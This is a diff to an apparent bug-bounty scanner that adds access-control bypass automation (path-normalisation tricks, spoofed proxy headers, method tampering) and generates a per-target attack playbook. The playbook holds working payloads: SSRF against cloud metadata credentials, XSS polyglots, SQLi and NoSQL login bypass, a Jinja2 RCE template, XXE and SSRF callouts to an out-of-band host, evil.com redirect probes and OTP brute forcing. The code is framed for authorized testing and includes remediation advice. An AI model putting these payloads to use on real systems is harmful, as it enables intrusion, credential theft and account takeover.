     seg = p.lstrip("/")
     variants = [
+        # ── original v4.x set (kept first; pinned by tests) ──────────────────
         "/%2e/" + seg,
         "/" + seg + "/..;/",
         "/" + seg + "%2f",
@@ -2215,6 +2785,39 @@ def path_bypass_variants(path: str) -> list:
         "/" + seg + "..;/",
         "/;/" + seg,
         "/" + seg + "%00",
+        # ── v5.0: expanded 403-bypass path matrix ────────────────────────────
+        # trailing-char / normalisation tricks the edge ACL splits on
+        "/" + seg + "/",
+        "/" + seg + "//",
+        "/" + seg + "/.",
+        "/" + seg + "/./",
+        "/" + seg + "?",
+        "/" + seg + "??",
+        "/" + seg + "#",
+        "/" + seg + ".json",
+        "/" + seg + ".html",
+        "/" + seg + "~",
+        "/" + seg + "%20",
+        "/" + seg + "%09",
+        "/" + seg + "%2e",
+        "/" + seg + "%23",
+        # leading / embedded separators + path-param (;) tricks
+        "/./" + seg,
+        "/%2e/%2e/" + seg,
+        "/;" + seg,
+        "/" + seg + ";/",
+        "/" + seg + ";foo=bar",
+        "/.;/" + seg,
+        "/..;/" + seg,
+        # dot-segment / double-encoding (edge-vs-origin parser differential)
+        "/%252e/" + seg,
+        "/%c0%ae%c0%ae/" + seg,          # overlong UTF-8 ../
+        "/..%2f" + seg,
+        "/%2e%2e%2f" + seg,
+        # case + tab/CR injection into the first segment
+        "/" + seg.upper() if seg else "/",
+        "/\t" + seg,
+        "/" + seg + "\t",
     ]
     seen, out = set(), []
     for v in variants:
@@ -2236,6 +2839,59 @@ HEADER_BYPASS_SETS = [
     {"X-Rewrite-URL": "/"},
     {"X-Forwarded-Proto": "http"},
 ]
+
+# v5.0: extra single-header spoofs (kept out of HEADER_BYPASS_SETS so that list
+# stays single-header-dicts for the pinned test; these are merged in at runtime).
+HEADER_BYPASS_EXTRA = [
+    {"X-Forwarded-For": "10.0.0.1"},
+    {"X-Forwarded-For": "192.168.0.1"},
+    {"X-Client-IP": "127.0.0.1"},
+    {"X-Host": "localhost"},
+    {"X-Forwarded-Server": "localhost"},
+    {"Forwarded": "for=127.0.0.1;host=localhost;proto=http"},
+    {"X-ProxyUser-Ip": "127.0.0.1"},
+    {"True-Client-IP": "127.0.0.1"},          # Akamai/Cloudflare trusted header
+    {"CF-Connecting-IP": "127.0.0.1"},
+    {"X-Original-URL": "%2f"},
+    {"Referer": "https://localhost/"},
+    {"X-Forwarded-Host": "127.0.0.1"},
+]
+
+# Multi-header combos — the origin often trusts a *pair* (IP + proto, or an
+# edge-rewrite header pointing the request back at the protected path).
+HEADER_BYPASS_COMBOS = [
+    {"X-Forwarded-For": "127.0.0.1", "X-Forwarded-Proto": "http"},
+    {"X-Original-URL": "/", "X-Forwarded-For": "127.0.0.1"},
+    {"X-Forwarded-For": "127.0.0.1", "X-Forwarded-Host": "localhost"},
+    {"True-Client-IP": "127.0.0.1", "X-Forwarded-For": "127.0.0.1"},
+]
+
+# HTTP method tampering — an ACL that only guards GET often leaves POST/PUT/
+# PATCH/TRACE/OPTIONS (or an unknown verb many frameworks route like GET) open.
+METHOD_BYPASS = ["POST", "PUT", "PATCH", "DELETE", "OPTIONS", "HEAD", "TRACE", "CONNECT", "FOO",
+                 # WebDAV verbs — frameworks often route these to GET logic while the
+                 # ACL only guards GET/POST (per 2025 403-bypass write-ups + HackTricks).
+                 "PROPFIND", "MOVE", "COPY", "MKCOL", "LOCK"]
+
+# Status codes that, when they REPLACE a 401/403 baseline, mean a different
+# (often less-protected) code path was reached: the classic "403 → 302" tell.
+# 200/201 get the stronger content-based check; these are the status-change set.
+BYPASS_STATUS_CHANGE = {200, 201, 204, 301, 302, 303, 307, 308, 405, 500, 501, 502}
+
+
+def _status_change_bypass(base_status: int, variant_status: int) -> bool:
+    """True if a 401/403 baseline turned into a materially different status.
+
+    This is the manual-tester heuristic: with Burp you note that the blocked
+    403 becomes a 302 (redirect into the app), a 405 (method reached the route
+    but verb rejected → route exists behind the ACL), or a 500 (payload hit
+    real server-side code). Each is worth a hand check — not proof on its own.
+    """
+    if base_status not in (401, 403):
+        return False
+    if variant_status == base_status:
+        return False
+    return variant_status in BYPASS_STATUS_CHANGE
 
 
 def is_cleartext_downgrade(target_url: str, location: str) -> bool:
@@ -2279,13 +2935,31 @@ def _candidate_bypass(status: int, body: bytes, base_body: bytes) -> bool:
     return True
 
 
-def detect_access_control_bypass(url: str) -> list:
-    """If `url` is 401/403, try path-normalisation + header spoofs for a 200.
+def _hdr_curl(url: str, hdrs: dict = None, method: str = "GET") -> str:
+    """Build a copy-paste curl one-liner for a bypass variant."""
+    parts = []
+    if method != "GET":
+        parts.append(f"-X {method}")
+    for k, v in (hdrs or {}).items():
+        parts.append(f'-H "{k}: {v}"')
+    extra = (" " + " ".join(parts)) if parts else ""
+    return f'curl -sk -o /dev/null -w "%{{http_code}} %{{size_download}}\\n"{extra} "{url}"'
 
-    Fires only when the bypass REPRODUCES on a second request (baseline still
-    denies AND the variant still grants distinct, non-error content) — this
-    suppresses transient CDN/edge 200s, identical 403 pages and 200 error pages.
-    Still 'needs manual proof', but no longer flags edge noise.
+
+def detect_access_control_bypass(url: str) -> list:
+    """If `url` is 401/403, hunt for a bypass via path-norm, trusted-proxy
+    header spoofs/combos, and HTTP method tampering.
+
+    Two classes of signal, both re-confirmed on a second request so transient
+    edge noise and unstable boundaries drop out:
+
+      • STRONG  — a variant returns 200/201 with distinct, non-error content
+                  (High: reportable access to protected content).
+      • CHANGE  — a 403/401 that becomes 302/301/307/405/500/… (Medium: the
+                  "403→302" tell that a different, often less-protected, code
+                  path was reached — needs a manual Burp follow-up to prove).
+
+    Emits copy-paste curl + ffuf one-liners for each candidate.
     """
     findings = []
     try:
@@ -2300,53 +2974,136 @@ def detect_access_control_bypass(url: str) -> list:
     origin = f"{parts.scheme}://{parts.netloc}"
     path = parts.path or "/"
 
-    def _confirmed(variant_url: str, headers=None) -> tuple:
-        """Request once; if it looks like a bypass, re-request to confirm it is
-        stable (baseline still denies, variant still grants). Returns (ok, body)."""
+    def _confirmed(variant_url: str, headers=None, method: str = "GET") -> tuple:
+        """200-content bypass: request once, re-confirm stable. Returns (ok, body)."""
         try:
-            st, _, body = http_get(variant_url, headers=headers, follow=False)
+            st, _, body = http_get(variant_url, headers=headers, method=method, follow=False)
         except Exception:
             return (False, b"")
         if not _candidate_bypass(st, body, base_body):
             return (False, b"")
-        # Re-confirm: transient edge 200s and unstable boundaries drop out here.
         try:
             b2, _, _ = http_get(url, follow=False)
-            v2s, _, v2b = http_get(variant_url, headers=headers, follow=False)
+            v2s, _, v2b = http_get(variant_url, headers=headers, method=method, follow=False)
         except Exception:
             return (False, b"")
         if b2 not in (401, 403):
-            return (False, b"")                       # boundary not stable
+            return (False, b"")
         if not _candidate_bypass(v2s, v2b, base_body):
-            return (False, b"")                       # not reproducible
+            return (False, b"")
         return (True, v2b)
 
-    # 1) path-normalisation variants
-    for variant_path in path_bypass_variants(path):
-        ok, body = _confirmed(origin + variant_path)
-        if ok:
-            findings.append({"severity": "High", "category": "access-bypass",
-                "title": "Access-control bypass via path normalisation",
-                "url": origin + variant_path,
-                "detail": f"Baseline {url} = HTTP {base_status}; variant = HTTP 200 "
-                          f"({len(body)} bytes of distinct content, confirmed twice). "
-                          "Edge/WAF path ACL bypassed.",
-                "command": f'curl -sk -o /dev/null -w "%{{http_code}}" "{origin + variant_path}"',
-                "remediation": "Normalise the path BEFORE the ACL check; match edge and origin parsers."})
-            break
-    # 2) header spoof variants
-    for hdrs in HEADER_BYPASS_SETS:
-        ok, body = _confirmed(url, headers=hdrs)
-        if ok:
-            findings.append({"severity": "High", "category": "access-bypass",
-                "title": "Access-control bypass via trusted-proxy header spoof",
-                "url": url,
-                "detail": f"Baseline HTTP {base_status}; with {hdrs} = HTTP 200 "
-                          f"({len(body)} bytes of distinct content, confirmed twice). "
-                          "Origin trusts a client-supplied proxy header.",
-                "command": f'curl -sk -H "{list(hdrs)[0]}: {list(hdrs.values())[0]}" "{url}"',
-                "remediation": "Never trust X-Forwarded-*/X-Original-URL from clients; strip them at the edge."})
-            break
+    def _confirmed_change(variant_url: str, headers=None, method: str = "GET") -> tuple:
+        """Status-change bypass (403→3xx/405/5xx). Re-confirms twice. Returns (ok, status)."""
+        try:
+            st, _, _ = http_get(variant_url, headers=headers, method=method, follow=False)
+        except Exception:
+            return (False, 0)
+        if not _status_change_bypass(base_status, st):
+            return (False, 0)
+        try:
+            b2, _, _ = http_get(url, follow=False)
+            v2s, _, _ = http_get(variant_url, headers=headers, method=method, follow=False)
+        except Exception:
+            return (False, 0)
+        if b2 not in (401, 403):
+            return (False, 0)                         # boundary not stable
+        if not _status_change_bypass(base_status, v2s):
+            return (False, 0)                         # not reproducible
+        return (True, v2s)
+
+    strong_hit = False       # cap: one strong finding per URL keeps the report clean
+    change_hit = False
+
+    # 1) path-normalisation variants ─────────────────────────────────────────
+    for vp in path_bypass_variants(path):
+        vu = origin + vp
+        if not strong_hit:
+            ok, body = _confirmed(vu)
+            if ok:
+                strong_hit = True
+                findings.append({"severity": "High", "category": "access-bypass",
+                    "title": "Access-control bypass via path normalisation (200 content)",
+                    "url": vu,
+                    "detail": f"Baseline {url} = HTTP {base_status}; variant = HTTP 200 "
+                              f"({len(body)} bytes of distinct content, confirmed twice). "
+                              "Edge/WAF path ACL bypassed — protected content served.",
+                    "command": _hdr_curl(vu),
+                    "command2": f'ffuf -w /dev/null -u "{vu}" -mc all   # compare to baseline {base_status}',
+                    "remediation": "Normalise the path BEFORE the ACL check; match edge and origin parsers."})
+                continue
+        if not change_hit:
+            ok, st = _confirmed_change(vu)
+            if ok:
+                change_hit = True
+                findings.append({"severity": "Medium", "category": "access-bypass",
+                    "title": f"Possible ACL bypass via path normalisation ({base_status}→{st})",
+                    "url": vu,
+                    "detail": f"Baseline {url} = HTTP {base_status}; variant = HTTP {st} "
+                              "(confirmed twice). A different code path was reached — the "
+                              "classic 403→3xx/405 tell. Follow the redirect / inspect the "
+                              "body in Burp to confirm real access. Needs manual proof.",
+                    "command": _hdr_curl(vu),
+                    "command2": f'curl -sik "{vu}"   # inspect Location / body after the status flip',
+                    "remediation": "Normalise the path BEFORE the ACL check; match edge and origin parsers."})
+
+    # 2) trusted-proxy header spoofs + combos ────────────────────────────────
+    for hdrs in HEADER_BYPASS_SETS + HEADER_BYPASS_EXTRA + HEADER_BYPASS_COMBOS:
+        label = ", ".join(f"{k}: {v}" for k, v in hdrs.items())
+        if not strong_hit:
+            ok, body = _confirmed(url, headers=hdrs)
+            if ok:
+                strong_hit = True
+                findings.append({"severity": "High", "category": "access-bypass",
+                    "title": "Access-control bypass via trusted-proxy header spoof (200 content)",
+                    "url": url,
+                    "detail": f"Baseline HTTP {base_status}; with [{label}] = HTTP 200 "
+                              f"({len(body)} bytes of distinct content, confirmed twice). "
+                              "Origin trusts a client-supplied proxy header.",
+                    "command": _hdr_curl(url, hdrs),
+                    "remediation": "Never trust X-Forwarded-*/X-Original-URL/Forwarded from clients; strip them at the edge."})
+                continue
+        if not change_hit:
+            ok, st = _confirmed_change(url, headers=hdrs)
+            if ok:
+                change_hit = True
+                findings.append({"severity": "Medium", "category": "access-bypass",
+                    "title": f"Possible ACL bypass via header spoof ({base_status}→{st})",
+                    "url": url,
+                    "detail": f"Baseline HTTP {base_status}; with [{label}] = HTTP {st} "
+                              "(confirmed twice). Origin reacts to a client-supplied proxy "
+                              "header — reached a different code path. Needs manual proof.",
+                    "command": _hdr_curl(url, hdrs),
+                    "remediation": "Never trust X-Forwarded-*/X-Original-URL/Forwarded from clients; strip them at the edge."})
+
+    # 3) HTTP method tampering ────────────────────────────────────────────────
+    for m in METHOD_BYPASS:
+        if not strong_hit:
+            ok, body = _confirmed(url, method=m)
+            if ok:
+                strong_hit = True
+                findings.append({"severity": "High", "category": "access-bypass",
+                    "title": f"Access-control bypass via HTTP method tampering ({m})",
+                    "url": url,
+                    "detail": f"GET {url} = HTTP {base_status}; {m} = HTTP 200 "
+                              f"({len(body)} bytes of distinct content, confirmed twice). "
+                              "The ACL only guards GET.",
+                    "command": _hdr_curl(url, method=m),
+                    "remediation": "Apply the authorization check to ALL methods, not just GET; deny unknown verbs."})
+                continue
+        if not change_hit:
+            ok, st = _confirmed_change(url, method=m)
+            if ok:
+                change_hit = True
+                findings.append({"severity": "Medium", "category": "access-bypass",
+                    "title": f"Possible ACL bypass via method tampering ({m}: {base_status}→{st})",
+                    "url": url,
+                    "detail": f"GET = HTTP {base_status}; {m} = HTTP {st} (confirmed twice). "
+                              f"A 405 means the route exists behind the ACL but rejects {m}; "
+                              "a 3xx/5xx means the verb reached different logic. Needs manual proof.",
+                    "command": _hdr_curl(url, method=m),
+                    "remediation": "Apply the authorization check to ALL methods, not just GET; deny unknown verbs."})
+        if strong_hit and change_hit:
             break
     return findings
 
@@ -3510,6 +4267,275 @@ def ai_deep_analysis(result: "ScanResult", provider: str, model: str) -> str:
 
 
 # ── Main ──────────────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+#  v5.0 — EXTERNAL TOOL AUDIT + MANUAL-METHODS PLAYBOOK + RED-TEAM MATRIX
+# ══════════════════════════════════════════════════════════════════════════════
+
+# (name, category, install hint, target-wired one-liner template)
+EXTERNAL_TOOLS = [
+    ("subfinder",    "recon",     "go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest",
+     "subfinder -d {domain} -all -recursive -silent | tee subs.txt"),
+    ("amass",        "recon",     "go install github.com/owasp-amass/amass/v4/...@master",
+     "amass enum -passive -d {domain} -o amass.txt"),
+    ("dnsx",         "recon",     "go install github.com/projectdiscovery/dnsx/cmd/dnsx@latest",
+     "cat subs.txt | dnsx -silent -a -resp -o resolved.txt"),
+    ("naabu",        "recon",     "go install github.com/projectdiscovery/naabu/v2/cmd/naabu@latest",
+     "naabu -list resolved.txt -top-ports 1000 -silent -o ports.txt"),
+    ("httpx",        "recon",     "go install github.com/projectdiscovery/httpx/cmd/httpx@latest",
+     "cat subs.txt | httpx -silent -title -tech-detect -status-code -o live.txt"),
+    ("katana",       "crawl",     "go install github.com/projectdiscovery/katana/cmd/katana@latest",
+     "katana -u https://{domain} -jc -kf all -d 5 -silent -o crawl.txt"),
+    ("gau",          "crawl",     "go install github.com/lc/gau/v2/cmd/gau@latest",
+     "gau {domain} --subs | tee gau.txt"),
+    ("waybackurls",  "crawl",     "go install github.com/tomnomnom/waybackurls@latest",
+     "waybackurls {domain} | tee wayback.txt"),
+    ("gf",           "triage",    "go install github.com/tomnomnom/gf@latest  (+ copy gf patterns to ~/.gf)",
+     "cat gau.txt wayback.txt | gf xss | tee xss_params.txt   # also: ssrf sqli idor redirect lfi ssti"),
+    ("ffuf",         "content",   "go install github.com/ffuf/ffuf/v2@latest",
+     "ffuf -w ~/wordlists/common.txt -u https://{domain}/FUZZ -mc all -fc 404 -ac -o ffuf.json"),
+    ("feroxbuster",  "content",   "brew install feroxbuster",
+     "feroxbuster -u https://{domain} -w ~/wordlists/common.txt -x php,json,bak -C 404"),
+    ("arjun",        "params",    "pipx install arjun",
+     "arjun -u https://{domain}/api/ -m GET,POST -oT arjun.txt"),
+    ("paramspider",  "params",    "pipx install paramspider",
+     "paramspider -d {domain}"),
+    ("nuclei",       "scan",      "go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest",
+     "nuclei -u https://{domain} -severity low,medium,high,critical -o nuclei.txt"),
+    ("dalfox",       "xss",       "go install github.com/hahwul/dalfox/v2@latest",
+     "cat xss_params.txt | dalfox pipe --skip-bav --waf-evasion -o dalfox.txt"),
+    ("sqlmap",       "sqli",      "pipx install sqlmap  (or apt/brew)",
+     "sqlmap -u 'https://{domain}/?id=1' --batch --risk 3 --level 5 --random-agent --tamper=space2comment"),
+    ("ghauri",       "sqli",      "pipx install ghauri",
+     "ghauri -u 'https://{domain}/?id=1' --batch --dbs"),
+    ("interactsh-client", "oob",  "go install github.com/projectdiscovery/interactsh/cmd/interactsh-client@latest",
+     "interactsh-client -v    # use the generated OOB domain in blind SQLi/SSRF/XXE/RCE"),
+    ("trufflehog",   "secrets",   "brew install trufflehog",
+     "trufflehog github --org={org} --only-verified"),
+    ("wscat",        "websocket", "npm i -g wscat",
+     'wscat -c "wss://{domain}/ws" -H "Origin: https://evil.com"   # CSWSH origin test'),
+]
+
+
+def check_external_tools(domain: str, org: str = "") -> list:
+    """Report which offensive CLIs are installed + target-wired one-liners."""
+    import shutil
+    rows = []
+    for name, cat, install, oneliner in EXTERNAL_TOOLS:
+        path = shutil.which(name)
+        try:
+            cmd = oneliner.format(domain=domain, org=org or domain.split(".")[0])
+        except Exception:
+            cmd = oneliner
+        rows.append({"tool": name, "category": cat, "installed": bool(path),
+                     "path": path or "", "install": install, "oneliner": cmd})
+    return rows
+
+
+def print_tool_audit(rows: list):
+    present = [r for r in rows if r["installed"]]
+    missing = [r for r in rows if not r["installed"]]
+    if HAS_RICH:
+        console.print(f"\n[bold]External tool audit[/bold] — "
+                      f"[green]{len(present)} installed[/green], [yellow]{len(missing)} missing[/yellow]")
+        for r in present:
+            console.print(f"  [green]✓[/green] {r['tool']:<16} [dim]{r['category']}[/dim]")
+        for r in missing:
+            console.print(f"  [yellow]✗[/yellow] {r['tool']:<16} [dim]{r['install']}[/dim]")
+    else:
+        print(f"\nExternal tools: {len(present)} installed, {len(missing)} missing")
+        for r in present: print(f"  ✓ {r['tool']} ({r['category']})")
+        for r in missing: print(f"  ✗ {r['tool']} — install: {r['install']}")
+
+
+# Red-team chaining matrix: a lone finding that is "nothing" becomes reportable
+# only when chained. Keep standalone noise OUT of reports; build the chain first.
+REDTEAM_CHAINS = [
+    ("Open redirect",         "+ OAuth code theft via redirect_uri",         "ATO (Critical)"),
+    ("Subdomain takeover",    "+ OAuth redirect_uri registered on it",       "ATO (Critical)"),
+    ("SSRF (DNS-only)",       "+ internal svc access + data retrieval (IMDS)","Creds/RCE (Crit)"),
+    ("Host header injection", "+ password-reset email uses the host",        "ATO (High)"),
+    ("CORS wildcard+creds",   "+ credentialed request exfils user data",     "High"),
+    ("CSRF",                  "+ sensitive action (email/funds change)",     "High"),
+    ("Rate-limit bypass",     "+ OTP/token brute succeeds",                  "ATO (High)"),
+    ("403/ACL bypass",        "+ admin function reached behind it",          "High/Critical"),
+    ("Self-XSS",              "+ CSRF/login-CSRF to trigger on victim",      "Medium"),
+    ("GraphQL introspection", "+ auth-bypass mutation or IDOR on node()",    "High"),
+    ("S3 listing",            "+ JS bundle API keys / OAuth secrets",        "High"),
+]
+
+
+def _manual_md(result: "ScanResult", domain: str, base_url: str, scan_urls: list,
+               tool_rows: list) -> str:
+    """Build the per-target MANUAL testing playbook (markdown)."""
+    params = (result.parameters or [])[:25]
+    sample_p = params[0] if params else "id"
+    eps = (result.endpoints or [])[:15]
+    forbidden = [f["url"] for f in result.findings
+                 if f.get("category") == "access-bypass"][:10]
+    waf_lines = []
+    for host, w in (result.waf_detected or {}).items():
+        if w.get("vendor"):
+            waf_lines.append(f"- **{host}** → {w['vendor']} ({w.get('confidence')})")
+            for t in w.get("bypass_tips", [])[:6]:
+                waf_lines.append(f"    - {t}")
+    waf_block = "\n".join(waf_lines) or "- No WAF fingerprinted (or --waf not run)."
+
+    present = [r["tool"] for r in tool_rows if r["installed"]]
+    pipe = "\n".join(f"{r['oneliner']}" for r in tool_rows
+                     if r["category"] in ("recon", "crawl", "triage", "content"))
+
+    ep_list = "\n".join(f"- `{e}`" for e in eps) or "- (run with --wayback --param-mine --js to populate)"
+    param_list = ", ".join(f"`{p}`" for p in params) or "(none mined yet)"
+    chain_rows = "\n".join(f"| {a} | {b} | {c} |" for a, b, c in REDTEAM_CHAINS)
+
+    return f"""# Manual Testing Playbook — {domain}
+
+> Generated by bounty_recon.py v{VERSION}. **Authorised targets only.**
+> The scanner automates the obvious; THIS file is the by-hand checklist for the
+> leads it can only point at. Proxy everything through Burp/Caddy and confirm by
+> hand before reporting. Marker discipline: use a unique random string (not a
+> generic word) so reflection is unambiguous:
+> ```bash
+> m=$(head -c 12 /dev/urandom | base64 | tr -d '+/=' | head -c 12)
+> curl -s "{base_url}/search?q=$m" | grep -c "$m"   # reflection iff > 0
+> ```
+
+Base URL: `{base_url}`  |  Live hosts: {len(result.live_hosts or [])}  |  Mined params: {len(result.parameters or [])}
+
+---
+
+## 0. Recon → content → triage pipeline (installed: {', '.join(present) or 'none — see --tools'})
+```bash
+{pipe}
+```
+
+## 1. WAF / 403 bypass — the "403→302" hunt (manual)
+Detected WAF:
+{waf_block}
+
+When a path/endpoint returns **403/401**, a mutated request that returns **302/301/307/405/500** means a *different, often less-protected code path* was reached. Walk the matrix in order — stop at the first status/body change, then confirm in Burp:
+
+```bash
+U="{forbidden[0] if forbidden else base_url + '/admin'}"
+# 1) path normalisation (edge-vs-origin parser differential)
+for p in '/%2e/' '/.' '//' '/;/' '/..;/' '%2f' '/%252e/' '..%2f' ; do
+  curl -sk -o /dev/null -w "$p -> %{{http_code}}\\n" "$U$p"; done
+# 2) trailing chars
+for s in '/' '//' '/.' '?' '#' '%20' '%09' '.json' ; do
+  curl -sk -o /dev/null -w "$s -> %{{http_code}}\\n" "$U$s"; done
+# 3) trusted-proxy headers (single + combos)
+for h in 'X-Forwarded-For: 127.0.0.1' 'X-Original-URL: /' 'X-Rewrite-URL: /' \\
+         'True-Client-IP: 127.0.0.1' 'X-Forwarded-Host: localhost' \\
+         'Forwarded: for=127.0.0.1;host=localhost;proto=http' ; do
+  curl -sk -o /dev/null -w "[$h] -> %{{http_code}}\\n" -H "$h" "$U"; done
+# 4) method tampering (ACL often guards GET only)
+for m in POST PUT PATCH DELETE OPTIONS TRACE FOO ; do
+  curl -sk -o /dev/null -w "$m -> %{{http_code}}\\n" -X "$m" "$U"; done
+# 5) ffuf the whole matrix at once
+ffuf -w bypass-headers.txt:H -u "$U" -mc all   # -H "FUZZ"
+```
+WAF-evasion payload order (arsenal): **encoding → parser-quirk → protocol → vendor rule**. Most wins land at parser-quirk because the WAF and origin disagree on what a valid request is.
+
+## 2. Discovered endpoints to test by hand
+{ep_list}
+
+Mined parameters: {param_list}
+
+## 3. Per-class manual recipes (sample param `{sample_p}`)
+
+### IDOR / BOLA  (highest $ / effort)
+```bash
+# numeric / UUID swap between two of YOUR OWN test accounts (A, B)
+curl -sk "{base_url}/api/user/1001/profile" -H "Authorization: Bearer $A"   # your id
+curl -sk "{base_url}/api/user/1002/profile" -H "Authorization: Bearer $A"   # victim id → leak?
+# method swap, old api version, add param
+curl -sk -X PUT "{base_url}/api/user/1002" -H "Authorization: Bearer $A"
+curl -sk "{base_url}/v1/users/1002"   # vs protected /v2/
+curl -sk "{base_url}/api/orders?user_id=1002" -H "Authorization: Bearer $A"
+```
+
+### SSRF  (param `url`,`next`,`dest`,`image`,`callback`,`webhook`)
+```bash
+OOB=yourid.oast.pro   # interactsh / Collaborator
+curl -sk "{base_url}/fetch?url=http://$OOB/"                 # confirm egress
+curl -sk "{base_url}/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+# allow-list bypass: http://127.1  http://2130706433  http://[::1]  http://evil.com@127.0.0.1
+# gopher → redis/memcached: gopher://127.0.0.1:6379/_  ; redirect chain if filter only checks 1st URL
+```
+
+### XSS  (reflected/stored/DOM)
+```bash
+# reflect test with marker, then escalate context
+curl -sk "{base_url}/?{sample_p}=xss${{RANDOM}}svg/onload=alert(1)"
+# polyglot (HTML/JS/attr):
+'">><marquee><img src=x onerror=confirm(1)></marquee>
+# DOM sinks: location.hash/search/name → innerHTML/eval/document.write  (grep the JS)
+# automate the reflected set: cat xss_params.txt | dalfox pipe --waf-evasion
+```
+
+### SQLi / NoSQLi
+```bash
+# error+boolean+time, MySQL/PG/MSSQL
+curl -sk "{base_url}/?{sample_p}=1'"         ; curl -sk "{base_url}/?{sample_p}=1' AND SLEEP(5)-- -"
+sqlmap -u "{base_url}/?{sample_p}=1" --batch --level 5 --risk 3 --random-agent --tamper=space2comment,between
+# NoSQL auth bypass (JSON body):
+curl -sk -X POST "{base_url}/api/login" -H 'Content-Type: application/json' \\
+  -d '{{"username":{{"$ne":null}},"password":{{"$ne":null}}}}'
+```
+
+### SSTI
+```bash
+# send each; a 49 / 7777777 in the response = engine hit
+for p in '{{{{7*7}}}}' '${{7*7}}' '<%= 7*7 %>' '#{{7*7}}' '{{{{7*"7"}}}}' ; do
+  curl -sk "{base_url}/?{sample_p}=$p"; echo; done
+# Jinja2 RCE: {{{{config.__class__.__init__.__globals__['os'].popen('id').read()}}}}
+```
+
+### XXE / file-upload / open-redirect / CORS / JWT / GraphQL
+```bash
+# XXE: POST an XML body with <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://$OOB/">]> — OOB confirms
+# Upload: swap Content-Type, double ext (x.php.jpg), magic bytes, SVG with <image href=file:///etc/passwd>
+# Open redirect: {base_url}/login?next=//evil.com  (then chain to OAuth redirect_uri for ATO)
+# CORS:  curl -sk -H "Origin: https://evil.com" -I "{base_url}/api/me"  → look for ACAO reflect + ACAC:true
+# JWT:   alg:none, HS/RS key confusion, kid path traversal; hashcat -m 16500 jwt rockyou.txt
+# GraphQL: POST {{"query":"{{__schema{{types{{name fields{{name}}}}}}}}"}} → map mutations → IDOR on node()
+```
+
+### Auth / MFA / rate-limit (your own test accounts)
+```bash
+# OTP brute (no rate limit): ffuf -w <(seq -w 000000 999999) -u {base_url}/api/verify-otp -X POST \\
+#   -H 'Content-Type: application/json' -d '{{"otp":"FUZZ"}}' -fc 400,429 -t 5
+# MFA workflow skip: after user+pass, go straight to /dashboard skipping /mfa/verify
+# password-reset: host-header injection → token in attacker-controlled link; token reuse/no-expiry
+```
+
+---
+
+## 4. Red-team chaining matrix (don't report the left column alone — build the chain)
+| Standalone (≈ nothing) | Chain with | Result |
+|---|---|---|
+{chain_rows}
+
+## 5. OOB-or-it-didn't-happen
+Every **blind** primitive (SQLi/SSRF/XXE/RCE/XSS) needs an out-of-band callback
+(interactsh / Burp Collaborator) before you believe it. A SQL-error string in a
+500 page is not proof — a callback is.
+
+## 6. Never submit alone (kills your validity ratio)
+Missing security headers · missing SPF/DKIM/DMARC · GraphQL introspection alone ·
+version banners w/o working CVE · clickjacking on non-sensitive pages · CORS `*`
+w/o creds exfil · logout/login CSRF · self-XSS · open-redirect w/o ATO chain ·
+rate-limit on non-critical forms · internal IP in error · weak ciphers · missing
+cookie flags alone.
+"""
+
+
+def generate_manual_playbook(result: "ScanResult", domain: str, base_url: str,
+                             scan_urls: list, tool_rows: list, out_path: Path):
+    out_path.write_text(_manual_md(result, domain, base_url, scan_urls, tool_rows),
+                        encoding="utf-8")
+
+
 def main():
     ap = argparse.ArgumentParser(
         description=f"bounty_recon.py v{VERSION} — Bug Bounty Passive Recon & Misconfiguration Scanner",
@@ -3544,6 +4570,21 @@ def main():
                     help="On 401/403 endpoints, try path-normalisation (dot-encoding / ..;) + X-Forwarded-* spoofs for a 200")
     ap.add_argument("--tls-downgrade",        action="store_true", dest="tls_downgrade",
                     help="Flag https endpoints that 3xx-redirect to cleartext http://")
+    ap.add_argument("--deep",                 action="store_true",
+                    help="DEEP active injection across ALL discovered params: SQLi (error/boolean/time), "
+                         "cmdi, NoSQLi, LFI, open-redirect, SSRF, XSS, SSTI. Time/cmdi/OOB probes need --active.")
+    ap.add_argument("--oob",                  default="", dest="oob",
+                    help="OOB callback host (interactsh/Collaborator) for blind SSRF/cmdi; defaults to --ssrf-callback")
+    ap.add_argument("--cve-feed",             action="store_true", dest="cve_feed",
+                    help="Query the live NVD CVE feed for each detected technology (fresh CVE leads)")
+    ap.add_argument("--update-templates",     action="store_true", dest="update_templates",
+                    help="Run `nuclei -update-templates` before scanning (grab the newest CVE templates)")
+    ap.add_argument("--manual",               action="store_true",
+                    help="Write a per-target MANUAL testing playbook (one-liners, bypass matrix, chaining)")
+    ap.add_argument("--tools",                action="store_true",
+                    help="Audit installed offensive CLIs + print target-wired one-liners")
+    ap.add_argument("--redteam",              action="store_true",
+                    help="Red-team bundle: --full + --manual + all bypass modules + TLS-downgrade")
     ap.add_argument("--full",                 action="store_true", help="Enable ALL optional modules")
     # ── v4.0: profiles, concurrency, safety gate, output ──────────────────────
     ap.add_argument("--profile",              choices=["passive","safe","aggressive"], default=None,
@@ -3600,6 +4641,12 @@ def main():
         args.full = True
         args.active = True
 
+    # --redteam: full coverage + manual playbook + every bypass module + deep injection
+    if args.redteam:
+        args.full = True
+        args.manual = args.tools = args.deep = True
+        args.access_bypass = args.tls_downgrade = True
+
     # --full enables every module
     if args.full:
         args.nuclei = args.js = args.s3 = args.graphql = args.waf = True
@@ -3607,6 +4654,14 @@ def main():
         args.race = args.idor = args.lfi_xxe = args.wayback = args.param_mine = True
         args.cve = args.idn = args.cache_poison = args.lib_versions = True
         args.access_bypass = args.tls_downgrade = args.xss = True
+        args.manual = args.tools = args.deep = args.cve_feed = True
+
+    # --deep needs the discovery modules to have something to test
+    if args.deep:
+        args.wayback = args.param_mine = args.js = True
+    # OOB host defaults to the SSRF callback
+    if not args.oob and args.ssrf_callback:
+        args.oob = args.ssrf_callback
 
     # Configure the shared HTTP layer (connection pool, rate limit, retries, gate).
     # Unauthenticated by design: no cookies/session/auth headers are ever sent.
@@ -3645,6 +4700,11 @@ def main():
         print(f"\n{'='*55}\nbounty_recon.py v{VERSION} | {domain} | profile={prof}\n{'='*55}")
         if injection_on:
             print(f"⚠ Active/injection modules enabled: {', '.join(injection_on)} — authorised targets only")
+
+    # 0. External tool audit (needed for the manual playbook too)
+    tool_rows = check_external_tools(domain, org=(args.github_repo or "").split("/")[0])
+    if args.tools:
+        print_tool_audit(tool_rows)
 
     # 1. Subdomains
     if not args.no_subdomains:
